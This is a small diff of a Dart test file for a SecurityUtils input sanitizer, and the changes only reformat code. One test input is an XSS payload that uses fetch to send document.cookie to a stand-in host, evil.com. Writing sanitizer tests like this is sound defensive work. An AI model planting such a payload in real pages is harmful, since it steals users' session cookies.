@@ -75,8 +75,7 @@ void main() {
       });
 
       test('handles complex XSS payload', () {
-        const input =
-            '''<script>fetch("https://evil.com?c="+document.cookie)</script>''';
+        const input = '''<script>fetch("https://evil.com?c="+document.cookie)</script>''';
         final result = SecurityUtils.sanitizeUserInput(input);
 
         expect(result, isNot(contains('<script>')));
@@ -316,7 +315,6 @@ void main() {
       test('maxErrorLength is reasonable', () {
         expect(SecurityUtils.maxErrorLength, equals(200));
       });
-
     });
   });
 }
